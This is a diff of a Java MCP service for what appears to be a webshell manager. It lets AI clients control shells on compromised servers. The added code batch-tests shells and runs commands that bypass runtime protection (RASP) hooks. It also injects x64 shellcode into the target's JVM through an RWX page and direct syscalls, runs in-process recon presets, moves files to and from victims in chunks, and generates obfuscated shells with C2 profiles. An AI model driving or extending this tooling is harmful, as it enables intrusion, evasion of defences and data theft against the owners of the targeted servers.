+                // 正常时 test 会顺手刷新 sessionId，失败就丢掉缓存重新初始化。
                 closeShell(sid);
             }
             sh = getShell(a);
-            // DB encoding is always loaded via Db.getOneShell -> setEncoding
             String dbEncoding = sh.getEncoding() == null ? "" : sh.getEncoding().trim();
             boolean dbEmpty = dbEncoding.isEmpty();
             if (encOverride != null) {
                 sh.setEncoding(encOverride);
             } else {
-                // init with DB value (fallback UTF-8); auto-detect only if empty or force auto
                 sh.setEncoding(safeEncoding(dbEncoding));
             }
-            if (!sh.initShellOpertion()) throw new RuntimeException("Shell \u521d\u59cb\u5316\u5931\u8d25" + (sh.lastInitError != null ? ": " + sh.lastInitError : ""));
+            if (!sh.initShellOpertion()) {
+                shellCache.invalidate(sid);
+                throw McpToolException.ioError("Shell \u521d\u59cb\u5316\u5931\u8d25" + (sh.lastInitError != null ? ": " + sh.lastInitError : ""), null);
+            }
             if (encOverride != null) {
-                // explicit charset: keep and sync module only
                 sh.setEncoding(safeEncoding(sh.getEncoding()));
             } else if (forceAuto || dbEmpty) {
-                // DB empty or encoding=auto: full detect (chcp + score) + persist
                 applyAutoEncoding(sh, dbEncoding, true);
             } else {
-                // DB has value: cheap stage1 verify (one chcp/locale); correct if mismatch
                 verifyEncodingWithProbe(sh, dbEncoding);
             }
             shellCache.put(sid, sh);
+            return sh;
+        } finally {
+            shellCache.unlockShell(sid);
         }
-        return sh;
+    }
+
+    /**
+     * \u6821\u9a8c\u7f13\u5b58 ShellEntity \u7684 payload \u4f1a\u8bdd\u662f\u5426\u8fd8\u6d3b\u7740\u3002
+     * test() \u5728 CSharp/Java payload \u91cc\u90fd\u4f1a\u8fd4\u56de\u5e76\u5199\u5165\u65b0\u7684 sessionId\uff0c\u76f8\u5f53\u4e8e\u4e00\u6b21\u4f4e\u8c03\u7684\u5fc3\u8df3\uff1b
+     * \u76ee\u6807\u7aef sessionTable \u4e22\u5931\uff08IIS \u56de\u6536/worker \u66f4\u6362\uff09\u65f6\u8fd4\u56de false\uff0c\u8c03\u7528\u65b9\u4f1a\u91cd\u5efa\u3002
+     */
+    private boolean probeCachedSession(ShellEntity sh) {
+        try {
+            Payload pl = sh.getPayloadModule();
+            return pl != null && pl.test();
+        } catch (Throwable t) {
+            return false;
+        }
     }
 
     /** \u8fd4\u56de\u975e\u7a7a encoding\uff0c\u7a7a/\u7a7a\u4e32/null \u56de\u9000 UTF-8 */
@@ -1890,9 +2238,8 @@ public class McpService implements Plugin {
     }
 
     static void closeShell(String sid) {
-        ShellEntity sh = shellCache.remove(sid);
-        if (sh != null) {
-            try { if (sh.getPayloadModule() != null) sh.getPayloadModule().close(); } catch (Exception ignored) {}
+        if (sid != null) {
+            shellCache.invalidate(sid);
         }
     }
 
@@ -2011,32 +2358,46 @@ public class McpService implements Plugin {
         return "\u514b\u9686\u5931\u8d25";
     }
 
-    private String shellBatchTest(Map<String, Object> a) {
+    private String shellBatchTest(Map<String, Object> a) throws InterruptedException {
         String group = (String) a.getOrDefault("group", "/");
         Vector<Vector<String>> rows = "/".equals(group) ? Db.getAllShell() : Db.getAllShell(group);
         if (rows.size() <= 1) return "\u65e0 Shell \u53ef\u6d4b\u8bd5";
         rows.remove(0);
+        int total = rows.size();
+        int done = 0;
         StringBuilder sb = new StringBuilder(); int ok = 0, fail = 0;
         for (Vector<String> row : rows) {
+            McpTaskManager.checkCancelledNow();
             String sid = row.get(0);
             String url = row.size()>1 ? row.get(1) : "";
+            done++;
+            McpTaskManager.emitProgress(done, (double) total, "testing " + done + "/" + total + ": " + sid);
             // Try from cache first
             ShellEntity cached = shellCache.get(sid);
             if (cached != null && cached.getPayloadModule() != null) {
                 try {
                     cached.getPayloadModule().getBasicsInfo();
-                    sb.append("[OK-\u7f13\u5b58] ").append(sid).append(" ").append(url).append("\n");
+                    String line = "[OK-\u7f13\u5b58] " + sid + " " + url + "\n";
+                    sb.append(line);
+                    McpTaskManager.emitOutput(line);
                     ok++; continue;
-                } catch (Exception e) { shellCache.remove(sid); }
+                } catch (Exception e) { shellCache.invalidate(sid); }
             }
             try {
                 java.util.HashMap<String, Object> args = new java.util.HashMap<>();
                 args.put("shellId", sid);
                 ShellEntity sh = getShellInit(args);
-                sb.append("[OK] ").append(sid).append(" ").append(url)
-                  .append(" encoding=").append(safeEncoding(sh.getEncoding())).append("\n");
+                String line = "[OK] " + sid + " " + url + " encoding=" + safeEncoding(sh.getEncoding()) + "\n";
+                sb.append(line);
+                McpTaskManager.emitOutput(line);
                 ok++;
-            } catch (Exception ex) { sb.append("[ERR] ").append(sid).append(" ").append(ex.getMessage()).append("\n"); fail++; }
+            } catch (Exception ex) {
+                shellCache.invalidateOnError(sid, ex);
+                String line = "[ERR] " + sid + " " + ex.getMessage() + "\n";
+                sb.append(line);
+                McpTaskManager.emitOutput(line);
+                fail++;
+            }
         }
         return "\u6279\u91cf\u6d4b\u8bd5: " + ok + " \u6210\u529f, " + fail + " \u5931\u8d25\n" + sb.toString();
     }
@@ -2240,6 +2601,72 @@ public class McpService implements Plugin {
         return result;
     }
 
+    /** JVM-level exec (Java payload only): target module JvmExecModule reaches native create/forkAndExec
+     *  via Unsafe.allocateInstance, bypassing every Java-layer RASP hook. mode auto|unsafe|reflect|pb. */
+    private String shellExecJvm(Map<String, Object> a) {
+        ShellEntity sh = getShellInit(a);
+        Payload pl = sh.getPayloadModule();
+        if (!"JavaDynamicPayload".equals(sh.getPayload())) {
+            return "shell_exec_jvm \u4ec5\u652f\u6301 JavaDynamicPayload (\u5f53\u524d: " + sh.getPayload() + ")";
+        }
+        try {
+            java.lang.reflect.Method m = pl.getClass().getMethod("jvmExec", String.class, String.class);
+            String mode = str(a.get("mode"));
+            String command = (String) a.get("command");
+            if (command == null || command.trim().isEmpty()) return "\u7f3a\u5c11\u53c2\u6570: command";
+            String result = (String) m.invoke(pl, command, mode == null ? "auto" : mode);
+            if (result == null || result.isEmpty()) return "(\u65e0\u8f93\u51fa)";
+            return result;
+        } catch (java.lang.reflect.InvocationTargetException ite) {
+            Throwable c = ite.getCause() != null ? ite.getCause() : ite;
+            return "\u6267\u884c\u5931\u8d25: " + briefTrace(c);
+        } catch (Exception e) {
+            return "\u6267\u884c\u5931\u8d25: " + e;
+        }
+    }
+
+    /** JVM-level x64 shellcode (Java payload only): target module JvmShellcodeModule stages a direct-syscall trampoline in
+     *  the JIT code cache, allocates an RWX page by syscall number and jumps into the payload inside java.exe. No DLL/JNA/
+     *  JNI/thread/child process and no kernel32/ntdll export call. Output: the payload's stdout/stderr are captured (process
+     *  std handles -> DELETE_ON_CLOSE temp file, read back by NtReadFile) and returned under "----- stdout -----"; shellcode
+     *  may also write into the {cap,len,data} buffer it receives in rdx ("----- out -----"). shellcode = hex text, or base64
+     *  when base64=1; capture=0 disables the std-handle redirection. cmd=whoami|dir|type|ps|env (+arg) runs a built-in preset:
+     *  recon commands implemented with Win32 APIs inside the JVM, i.e. no child process at all. */
+    private String jvmShellcode(Map<String, Object> a) {
+        ShellEntity sh = getShellInit(a);
+        Payload pl = sh.getPayloadModule();
+        if (!"JavaDynamicPayload".equals(sh.getPayload())) {
+            return "jvm_shellcode \u4ec5\u652f\u6301 JavaDynamicPayload (\u5f53\u524d: " + sh.getPayload() + ")";
+        }
+        try {
+            String sc = str(a.get("shellcode"));
+            String cmd = str(a.get("cmd"));
+            if ((sc == null || sc.trim().isEmpty()) && (cmd == null || cmd.trim().isEmpty())) return "\u7f3a\u5c11\u53c2\u6570: shellcode (hex \u6587\u672c) \u6216 cmd (whoami|dir|type|ps|env)";
+            boolean debug = "1".equals(str(a.get("debug")));
+            String result;
+            if (sc == null || sc.trim().isEmpty()) {                       // built-in in-process command preset
+                java.lang.reflect.Method m = pl.getClass().getMethod("jvmCmd", String.class);
+                String arg = str(a.get("arg"));
+                result = (String) m.invoke(pl, cmd.trim() + (arg == null || arg.isEmpty() ? "" : " " + arg));
+            } else if ("1".equals(str(a.get("base64")))) {
+                byte[] raw = java.util.Base64.getDecoder().decode(sc.trim());
+                java.lang.reflect.Method m = pl.getClass().getMethod("jvmShellcode", byte[].class);
+                result = (String) m.invoke(pl, new Object[]{raw});
+            } else {
+                boolean capture = !"0".equals(str(a.get("capture")));
+                java.lang.reflect.Method m = pl.getClass().getMethod("jvmShellcode", String.class, boolean.class, boolean.class);
+                result = (String) m.invoke(pl, sc, Boolean.valueOf(debug), Boolean.valueOf(capture));
+            }
+            if (result == null || result.isEmpty()) return "(\u65e0\u8f93\u51fa)";
+            return result;
+        } catch (java.lang.reflect.InvocationTargetException ite) {
+            Throwable c = ite.getCause() != null ? ite.getCause() : ite;
+            return "\u6267\u884c\u5931\u8d25: " + briefTrace(c);
+        } catch (Exception e) {
+            return "\u6267\u884c\u5931\u8d25: " + e;
+        }
+    }
+
     // --- File Operations ---
     private String fileList(Map<String, Object> a) {
         ShellEntity sh = getShellInit(a);
@@ -2342,50 +2769,157 @@ public class McpService implements Plugin {
     }
 
     // --- Upload local file directly (server reads, auto-chunks) ---
-    private String fileUploadLocal(Map<String, Object> a) {
+    private String fileUploadLocal(Map<String, Object> a) throws InterruptedException {
         String localPath = (String) a.get("localPath");
         String remotePath = (String) a.get("remotePath");
-        if (localPath == null || remotePath == null) return "\u7f3a\u5c11 localPath \u6216 remotePath";
-        java.io.File f = new java.io.File(localPath);
-        if (!f.exists()) return "\u672c\u5730\u6587\u4ef6\u4e0d\u5b58\u5728: " + localPath;
+        if (localPath == null || remotePath == null) throw McpToolException.invalidParam("\u7f3a\u5c11 localPath \u6216 remotePath");
+        java.nio.file.Path safeLocal = securityFilter.validateLocalFilePath(localPath, false);
+        java.io.File f = safeLocal.toFile();
+        if (!f.exists()) throw McpToolException.notFound("\u672c\u5730\u6587\u4ef6\u4e0d\u5b58\u5728: " + safeLocal);
         try {
             ShellEntity sh = getShellInit(a);
             Payload pl = sh.getPayloadModule();
-            byte[] data = java.nio.file.Files.readAllBytes(f.toPath());
+            byte[] data = java.nio.file.Files.readAllBytes(safeLocal);
             long size = f.length();
             if (size > 1048576) {
                 int chunkSize = sh.getOnceBigFileUploadByteNum();
                 if (chunkSize <= 0) chunkSize = 1048576;
                 long pos = 0;
                 while (pos < size) {
+                    McpTaskManager.checkCancelledNow();
                     int len = (int) Math.min(chunkSize, size - pos);
                     byte[] chunk = new byte[len];
                     System.arraycopy(data, (int) pos, chunk, 0, len);
                     pl.bigFileUpload(remotePath, pos, chunk);
                     pos += len;
+                    McpTaskManager.emitProgress((double) pos, (double) size, "uploaded " + pos + "/" + size + " bytes");
                 }
                 return "\u4e0a\u4f20\u6210\u529f! " + size + " bytes -> " + remotePath;
             } else {
                 boolean ok = pl.uploadFile(remotePath, data);
-                return ok ? "\u4e0a\u4f20\u6210\u529f! " + size + " bytes -> " + remotePath : "\u4e0a\u4f20\u5931\u8d25";
+                if (!ok) throw McpToolException.ioError("\u4e0a\u4f20\u5931\u8d25", null);
+                return "\u4e0a\u4f20\u6210\u529f! " + size + " bytes -> " + remotePath;
             }
-        } catch (Exception ex) { return "\u4e0a\u4f20\u5931\u8d25: " + ex.getMessage(); }
+        } catch (InterruptedException ie) { throw ie; }
+        catch (McpToolException mte) { throw mte; }
+        catch (Exception ex) { throw McpToolException.ioError("\u4e0a\u4f20\u5931\u8d25: " + ex.getMessage(), ex); }
     }
 
     // --- Download remote file directly to local (server writes) ---
+    // 超过 onceBigFileDownloadByteNum（默认 1MB）时走 bigFileDownload 分块写入，
+    // 避免整文件一个响应听在内存里（数百 MB 会撞超时/内存）。
     private String fileDownloadLocal(Map<String, Object> a) {
         String remotePath = (String) a.get("remotePath");
         String localPath = (String) a.get("localPath");
-        if (remotePath == null || localPath == null) return "\u7f3a\u5c11 remotePath \u6216 localPath";
+        if (remotePath == null || localPath == null) throw McpToolException.invalidParam("\u7f3a\u5c11 remotePath \u6216 localPath");
+        java.nio.file.Path safeLocal = securityFilter.validateLocalFilePath(localPath, true);
         try {
             ShellEntity sh = getShellInit(a);
             Payload pl = sh.getPayloadModule();
-            // Try small file first
+            java.nio.file.Path parent = safeLocal.getParent();
+            if (parent != null && !java.nio.file.Files.exists(parent)) java.nio.file.Files.createDirectories(parent);
+
+            long size = -1L;
+            try { size = pl.getFileSize(remotePath); } catch (Exception ignored) { }
+            int chunk = sh.getOnceBigFileDownloadByteNum();
+            if (chunk <= 0) chunk = 1048576;
+
+            if (size > chunk) {
+                int threads = sh.getBigFileDownloadThreadNum();
+                if (threads <= 0) threads = 5;
+                if (threads > 16) threads = 16;
+                final long total = size;
+                final int chunkSize = chunk;
+                final long chunkCount = (total + chunkSize - 1) / chunkSize;
+                final java.util.concurrent.atomic.AtomicLong cursor = new java.util.concurrent.atomic.AtomicLong(0);
+                final java.util.concurrent.atomic.AtomicLong done = new java.util.concurrent.atomic.AtomicLong(0);
+                final java.util.concurrent.atomic.AtomicReference<Exception> err =
+                        new java.util.concurrent.atomic.AtomicReference<Exception>();
+                final McpTaskManager.ExecutionContext taskCtx = McpTaskManager.currentContext();
+                final java.io.RandomAccessFile raf = new java.io.RandomAccessFile(safeLocal.toFile(), "rw");
+                raf.setLength(total);
+                final java.nio.channels.FileChannel fc = raf.getChannel();
+                java.util.List<Thread> workers = new java.util.ArrayList<Thread>();
+                for (int i = 0; i < threads; i++) {
+                    Thread worker = new Thread(new Runnable() {
+                        public void run() {
+                            while (err.get() == null) {
+                                if (taskCtx != null && taskCtx.isCancelled()) {
+                                    err.compareAndSet(null, new java.io.IOException("下载已取消"));
+                                    return;
+                                }
+                                long idx = cursor.getAndIncrement();
+                                if (idx >= chunkCount) {
+                                    return;
+                                }
+                                long off = idx * chunkSize;
+                                int want = (int) Math.min((long) chunkSize, total - off);
+                                int attempts = 0;
+                                while (true) {
+                                    byte[] part = null;
+                                    try {
+                                        part = pl.bigFileDownload(remotePath, off, want);
+                                    } catch (Exception e) {
+                                        part = null;
+                                    }
+                                    if (part != null && part.length > 0) {
+                                        try {
+                                            synchronized (fc) {
+                                                fc.position(off);
+                                                fc.write(java.nio.ByteBuffer.wrap(part));
+                                            }
+                                        } catch (Exception we) {
+                                            err.compareAndSet(null, we);
+                                            return;
+                                        }
+                                        long d = done.addAndGet(part.length);
+                                        if (taskCtx != null) {
+                                            taskCtx.reportProgress((double) d, (double) total,
+                                                    "downloaded " + d + "/" + total + " bytes");
+                                        }
+                                        break;
+                                    }
+                                    if (++attempts > 3) {
+                                        err.compareAndSet(null, new java.io.IOException(
+                                                "\u5206\u5757\u4e0b\u8f7d\u5931\u8d25 offset=" + off + "/" + total));
+                                        return;
+                                    }
+                                    try { Thread.sleep(300L * attempts); } catch (InterruptedException ie) {
+                                        Thread.currentThread().interrupt();
+                                        return;
+                                    }
+                                }
+                            }
+                        }
+                    }, "mcp-download-" + i);
+                    workers.add(worker);
+                    worker.start();
+                }
+                for (Thread worker : workers) {
+                    try { worker.join(); } catch (InterruptedException ie) {
+                        Thread.currentThread().interrupt();
+                        throw new java.io.IOException("\u4e0b\u8f7d\u88ab\u4e2d\u65ad");
+                    }
+                }
+                try { fc.close(); } catch (Exception ignored) { }
+                try { raf.close(); } catch (Exception ignored) { }
+                Exception failure = err.get();
+                if (failure != null) {
+                    throw failure;
+                }
+                if (done.get() != total) {
+                    throw new java.io.IOException("\u4e0b\u8f7d\u4e0d\u5b8c\u6574: " + done.get() + "/" + total);
+                }
+                return "\u4e0b\u8f7d\u6210\u529f! " + total + " bytes -> " + safeLocal
+                        + " (chunked " + chunkSize + "B x " + threads + " threads)";
+            }
+
             byte[] data = pl.downloadFile(remotePath);
-            if (data == null || data.length == 0) return "\u4e0b\u8f7d\u5931\u8d25: \u8fdc\u7a0b\u6587\u4ef6\u4e3a\u7a7a\u6216\u4e0d\u5b58\u5728";
-            java.nio.file.Files.write(java.nio.file.Paths.get(localPath), data);
-            return "\u4e0b\u8f7d\u6210\u529f! " + data.length + " bytes -> " + localPath;
-        } catch (Exception ex) { return "\u4e0b\u8f7d\u5931\u8d25: " + ex.getMessage(); }
+            if (data == null || data.length == 0) throw McpToolException.notFound("\u4e0b\u8f7d\u5931\u8d25: \u8fdc\u7a0b\u6587\u4ef6\u4e3a\u7a7a\u6216\u4e0d\u5b58\u5728");
+            java.nio.file.Files.write(safeLocal, data);
+            return "\u4e0b\u8f7d\u6210\u529f! " + data.length + " bytes -> " + safeLocal;
+        } catch (McpToolException mte) { throw mte; }
+        catch (Exception ex) { throw McpToolException.ioError("\u4e0b\u8f7d\u5931\u8d25: " + ex.getMessage(), ex); }
     }
 
 
@@ -2983,9 +3517,9 @@ public class McpService implements Plugin {
         Object dbInfoObj = a.get("dbInfo");
         DbInfo info = null;
         if (dbInfoObj instanceof Map) {
-            info = new Yaml().loadAs(new Yaml().dump(dbInfoObj), DbInfo.class);
+            info = McpJsonUtil.dbInfoFromMap((Map<?, ?>) dbInfoObj);
         } else if (dbInfoObj instanceof String && !isBlank(dbInfoObj)) {
-            info = new Yaml().loadAs((String) dbInfoObj, DbInfo.class);
+            info = McpJsonUtil.loadSafeDbInfo((String) dbInfoObj);
         }
         if (info == null) {
             info = new DbInfo();
@@ -3266,8 +3800,12 @@ public class McpService implements Plugin {
                 shellBytes = (byte[]) gen2.invoke(cryptionObj, password, secretKey);
             }
             if (shellBytes == null || shellBytes.length == 0) return "\u751f\u6210\u5931\u8d25: \u7a7a\u6587\u4ef6";
-            java.nio.file.Files.write(java.nio.file.Paths.get(genFile), shellBytes);
-            return "\u751f\u6210\u6210\u529f! \u6587\u4ef6: " + genFile + " (" + shellBytes.length + " bytes)"
+            java.nio.file.Path safeOut = securityFilter.validateLocalFilePath(genFile, true);
+            if (safeOut.getParent() != null && !java.nio.file.Files.exists(safeOut.getParent())) {
+                java.nio.file.Files.createDirectories(safeOut.getParent());
+            }
+            java.nio.file.Files.write(safeOut, shellBytes);
+            return "\u751f\u6210\u6210\u529f! \u6587\u4ef6: " + safeOut + " (" + shellBytes.length + " bytes)"
                 + " | URL: " + url + " | Payload: " + payload + " | Cryption: " + cryption
                 + " | Obfuscation: " + obfLevel + " | C2Profile: " + (c2Profile != null ? c2Profile : "\u65e0");
         } catch (Exception ex) { return "\u751f\u6210\u5931\u8d25: " + ex.getMessage(); }
@@ -3384,13 +3922,27 @@ public class McpService implements Plugin {
 
     // ==================== Config File ====================
     private String configRead(Map<String, Object> a) {
+        if (!activeConfig.isLocalFileAccessEnabled()) {
+            throw McpToolException.permissionDenied("Local file access is disabled (GSL5_MCP_LOCAL_FILE_ENABLED=false)");
+        }
         try { return new String(java.nio.file.Files.readAllBytes(java.nio.file.Paths.get("config.yaml")), StandardCharsets.UTF_8); }
-        catch (Exception e) { return "\u8bfb\u53d6\u5931\u8d25: " + e.getMessage(); }
+        catch (Exception e) { throw McpToolException.ioError("\u8bfb\u53d6\u5931\u8d25: " + e.getMessage(), e); }
     }
 
     private String configWrite(Map<String, Object> a) {
-        try { java.nio.file.Files.write(java.nio.file.Paths.get("config.yaml"), ((String)a.get("content")).getBytes(StandardCharsets.UTF_8)); return "\u5199\u5165\u6210\u529f"; }
-        catch (Exception e) { return "\u5199\u5165\u5931\u8d25: " + e.getMessage(); }
+        if (!activeConfig.isLocalFileAccessEnabled()) {
+            throw McpToolException.permissionDenied("Local file access is disabled (GSL5_MCP_LOCAL_FILE_ENABLED=false)");
+        }
+        if (activeConfig.isReadOnly()) {
+            throw McpToolException.permissionDenied("config_write is forbidden in read-only mode");
+        }
+        String content = (String) a.get("content");
+        if (content == null) throw McpToolException.invalidParam("Missing content");
+        try {
+            McpJsonUtil.loadSafeYamlMap(content);
+            java.nio.file.Files.write(java.nio.file.Paths.get("config.yaml"), content.getBytes(StandardCharsets.UTF_8));
+            return "\u5199\u5165\u6210\u529f";
+        } catch (Exception e) { throw McpToolException.ioError("\u5199\u5165\u5931\u8d25: " + e.getMessage(), e); }
     }
 
     private String oplogQuery(Map<String, Object> a) {
@@ -3416,7 +3968,8 @@ public class McpService implements Plugin {
     }
 
     private String shellBackup(Map<String, Object> a) {
-        String genFile = (String) a.getOrDefault("genFile", "shell_backup.txt");
+        String genFile = (String) a.getOrDefault("genFile", new File("tmp", "shell_backup.txt").getPath());
+        java.nio.file.Path safeOut = securityFilter.validateLocalFilePath(genFile, true);
         try {
             Vector<Vector<String>> rows = Db.getAllShell();
             if (rows.size() <= 1) return "\u65e0 Shell \u53ef\u5907\u4efd";
@@ -3424,25 +3977,32 @@ public class McpService implements Plugin {
             for (Vector<String> row : rows) {
                 sb.append(row.get(0)).append(" | ").append(row.size()>1?row.get(1):"").append(" | ").append(row.size()>4?row.get(4):"").append(" | ").append(row.size()>5?row.get(5):"").append("\n");
             }
-            java.nio.file.Files.write(java.nio.file.Paths.get(genFile), sb.toString().getBytes(StandardCharsets.UTF_8));
-            return "\u5df2\u5907\u4efd " + rows.size() + " \u4e2a Shell \u5230 " + genFile;
-        } catch (Exception ex) { return "\u5907\u4efd\u5931\u8d25: " + ex.getMessage(); }
+            if (safeOut.getParent() != null && !java.nio.file.Files.exists(safeOut.getParent())) {
+                java.nio.file.Files.createDirectories(safeOut.getParent());
+            }
+            java.nio.file.Files.write(safeOut, sb.toString().getBytes(StandardCharsets.UTF_8));
+            return "\u5df2\u5907\u4efd " + rows.size() + " \u4e2a Shell \u5230 " + safeOut;
+        } catch (Exception ex) { throw McpToolException.ioError("\u5907\u4efd\u5931\u8d25: " + ex.getMessage(), ex); }
     }
 
     private String mcpStatus(Map<String, Object> a) {
-        int shellCount = Db.getAllShell().size() - 1;
+        int shellCount = 0;
+        try { shellCount = Math.max(0, Db.getAllShell().size() - 1); } catch (Exception ignored) {}
         ensureAuthToken();
         StringBuilder sb = new StringBuilder();
         sb.append("GSL5 MCP Server\n");
         sb.append("  \u72b6\u6001: ").append(running ? "\u8fd0\u884c\u4e2d" : "\u5df2\u505c\u6b62").append("\n");
         sb.append("  \u7ed1\u5b9a: ").append(bindHost).append(":").append(port).append("\n");
-        sb.append("  Auth: ").append(authToken != null && !authToken.isEmpty() ? ("token " + maskToken(authToken)) : "off").append("\n");
+        sb.append("  \u6a21\u5f0f: ").append(activeConfig.getMode()).append("\n");
+        sb.append("  Auth: Bearer ").append(maskToken(authToken)).append("\n");
         sb.append("  Header: Authorization: Bearer <token>\n");
-        sb.append("  \u63a8\u8350: http://").append(preferredAccessHost()).append(":").append(port).append("/sse\n");
-        sb.append("  \u53ef\u8bbf\u95ee:\n");
-        for (String u : listAccessUrls()) sb.append("    ").append(u).append("/sse\n");
-        sb.append("  SSE \u5ba2\u6237\u7aef: ").append(sseSessions.size()).append("\n");
-        sb.append("  Shell \u603b\u6570: ").append(Math.max(0, shellCount)).append("\n");
+        sb.append("  \u63a8\u8350 Streamable HTTP: http://").append(preferredAccessHost()).append(":").append(port).append("/mcp\n");
+        sb.append("  \u517c\u5bb9 SSE: http://").append(preferredAccessHost()).append(":").append(port).append("/sse\n");
+        sb.append("  \u6d3b\u8dc3\u4f1a\u8bdd: ").append(sessionManager.getActiveSessionCount()).append("\n");
+        sb.append("  \u6d3b\u8dc3 SSE \u6d41: ").append(sessionManager.getActiveSseStreamCount()).append("/").append(sessionManager.getMaxSseSessions()).append("\n");
+        sb.append("  \u5728\u9014\u8bf7\u6c42: ").append(taskManager.getInFlightCount()).append(" | \u5f02\u6b65\u4efb\u52a1: ").append(taskManager.getActiveTaskCount()).append("\n");
+        sb.append("  \u7f13\u5b58 Shell: ").append(shellCache.size()).append(" | \u5206\u9875\u7f13\u5b58: ").append(outputPager.size()).append("\n");
+        sb.append("  Shell \u603b\u6570: ").append(shellCount).append("\n");
         sb.append("  DB \u6a21\u5f0f: ").append(core.ui.MainActivity.isRemoteDb ? "\u8fdc\u7a0b PostgreSQL" : "\u672c\u5730 SQLite");
         return sb.toString();
     }
@@ -3450,6 +4010,7 @@ public class McpService implements Plugin {
     private String mcpConfig(Map<String, Object> a) {
         String host = preferredAccessHost();
         String client = "claude";
+        String transport = "http";
         boolean doWrite = false;
         if (a != null) {
             if (a.get("host") != null) {
@@ -3460,75 +4021,68 @@ public class McpService implements Plugin {
                 String c = String.valueOf(a.get("client")).trim().toLowerCase();
                 if (!c.isEmpty()) client = c;
             }
+            if (a.get("transport") != null) {
+                String tr = String.valueOf(a.get("transport")).trim().toLowerCase();
+                if ("sse".equals(tr) || "http".equals(tr)) transport = tr;
+            }
             if (a.get("write") != null) {
                 String w = String.valueOf(a.get("write")).trim().toLowerCase();
                 doWrite = "1".equals(w) || "true".equals(w) || "yes".equals(w) || "on".equals(w);
             }
         }
+        if (doWrite && !activeConfig.isLocalFileAccessEnabled()) {
+            throw McpToolException.permissionDenied("Local file writes are disabled (GSL5_MCP_LOCAL_FILE_ENABLED=false)");
+        }
         ensureAuthToken();
         StringBuilder extra = new StringBuilder();
         extra.append("bind=").append(bindHost).append(":").append(port).append("\n");
         extra.append("config host=").append(host).append("\n");
-        extra.append("client=").append(client).append("\n");
-        extra.append("auth=").append(authToken != null && !authToken.isEmpty() ? ("token " + maskToken(authToken)) : "off").append("\n");
+        extra.append("client=").append(client).append(" transport=").append(transport).append("\n");
+        extra.append("auth=bearer ").append(maskToken(authToken)).append("\n");
         extra.append("all access URLs:\n");
-        for (String u : listAccessUrls()) extra.append("  ").append(u).append("/sse\n");
+        for (String u : listAccessUrls()) {
+            extra.append("  ").append(u).append("/mcp\n");
+            extra.append("  ").append(u).append("/sse\n");
+        }
         extra.append("\n");
 
         StringBuilder body = new StringBuilder();
         if ("codex".equals(client) || "openai".equals(client)) {
-            body.append("--- Codex TOML ---\n").append(buildCodexToml(host)).append("\n");
+            body.append("--- Codex TOML ---\n").append(buildCodexToml(host, transport)).append("\n");
             if (doWrite) body.append(doWriteCodexConfig(true)).append("\n");
         } else if ("all".equals(client) || "both".equals(client)) {
-            body.append("--- Claude JSON ---\n").append(buildMcpJson(host)).append("\n");
-            body.append("--- Codex TOML ---\n").append(buildCodexToml(host)).append("\n");
+            body.append("--- Claude JSON ---\n").append(buildMcpJson(host, transport)).append("\n");
+            body.append("--- Codex TOML ---\n").append(buildCodexToml(host, transport)).append("\n");
             if (doWrite) {
                 body.append(doWriteClaudeConfigs(true)).append("\n");
                 body.append(doWriteCodexConfig(true)).append("\n");
             }
         } else {
-            // claude default
-            body.append("--- Claude JSON ---\n").append(buildMcpJson(host)).append("\n");
+            body.append("--- Claude JSON ---\n").append(buildMcpJson(host, transport)).append("\n");
             if (doWrite) body.append(doWriteClaudeConfigs(true)).append("\n");
         }
 
-        if (a != null && a.get("outputPath") != null) {
+        if (a != null && a.get("outputPath") != null && !String.valueOf(a.get("outputPath")).trim().isEmpty()) {
             String outPath = String.valueOf(a.get("outputPath"));
+            java.nio.file.Path safeOut = securityFilter.validateLocalFilePath(outPath, true);
             try {
                 String content;
-                if ("codex".equals(client) || "openai".equals(client)) content = buildCodexToml(host);
-                else if ("all".equals(client) || "both".equals(client)) content = buildMcpJson(host) + "\n\n" + buildCodexToml(host);
-                else content = buildMcpJson(host);
-                Files.write(Paths.get(outPath), content.getBytes(StandardCharsets.UTF_8));
-                return "\u5df2\u5199\u5165: " + outPath + "\n" + extra + body;
+                if ("codex".equals(client) || "openai".equals(client)) content = buildCodexToml(host, transport);
+                else if ("all".equals(client) || "both".equals(client)) content = buildMcpJson(host, transport) + "\n\n" + buildCodexToml(host, transport);
+                else content = buildMcpJson(host, transport);
+                if (safeOut.getParent() != null && !Files.exists(safeOut.getParent())) {
+                    Files.createDirectories(safeOut.getParent());
+                }
+                Files.write(safeOut, content.getBytes(StandardCharsets.UTF_8));
+                return "\u5df2\u5199\u5165: " + safeOut + "\n" + extra + body;
             } catch (Exception e) {
-                return "\u5199\u5165\u5931\u8d25: " + e.getMessage() + "\n\n" + extra + body;
+                throw McpToolException.ioError("\u5199\u5165\u5931\u8d25: " + e.getMessage(), e);
             }
         }
         if (!doWrite) {
-            extra.append("\u63d0\u793a: write=true \u53ef\u5199\u5165\u672c\u673a\u9ed8\u8ba4 Claude/Codex \u914d\u7f6e\u8def\u5f84; client=claude|codex|all\n\n");
+            extra.append("\u63d0\u793a: write=true \u53ef\u5199\u5165\u672c\u673a\u9ed8\u8ba4 Claude/Codex \u914d\u7f6e\u8def\u5f84; client=claude|codex|all; transport=http|sse\n\n");
         }
         return extra + body.toString();
-    }
-    class ConfigHandler implements HttpHandler {
-        public void handle(HttpExchange ex) throws IOException {
-            if ("OPTIONS".equals(ex.getRequestMethod())) {
-                ex.getResponseHeaders().set("Access-Control-Allow-Origin", "*");
-                ex.getResponseHeaders().set("Access-Control-Allow-Headers", "Content-Type, Authorization, X-MCP-Token");
-                sendJson(ex, 200, "{}");
-                return;
-            }
-            if (!requireAuth(ex)) return;
-            if ("GET".equals(ex.getRequestMethod())) {
-                String content = configRead(null);
-                sendJson(ex, 200, j("content", content));
-            } else {
-                byte[] bodyBytes = functions.readInputStream(ex.getRequestBody());
-                String body = new String(bodyBytes, StandardCharsets.UTF_8);
-                java.nio.file.Files.write(java.nio.file.Paths.get("config.yaml"), body.getBytes(StandardCharsets.UTF_8));
-                sendJson(ex, 200, j("status","ok","message","\u5199\u5165\u6210\u529f"));
-            }
-        }
     }
 
     // ==================== Serialization ====================
@@ -3636,11 +4190,767 @@ public class McpService implements Plugin {
         }
         return sb.toString();
     }
-    private static void sendJson(HttpExchange ex, int code, String json) throws IOException {
-        byte[] bytes = json.getBytes(StandardCharsets.UTF_8);
-        ex.getResponseHeaders().set("Content-Type", "application/json; charset=utf-8");
-        ex.sendResponseHeaders(code, bytes.length);
-        ex.getResponseBody().write(bytes);
-        ex.close();
+    // ==================== GENERIC PLUGIN DRIVER (plugin_invoke, 2026-11-26) ====================
+    // Reflectively instantiates any scanned plugin, fills its input components,
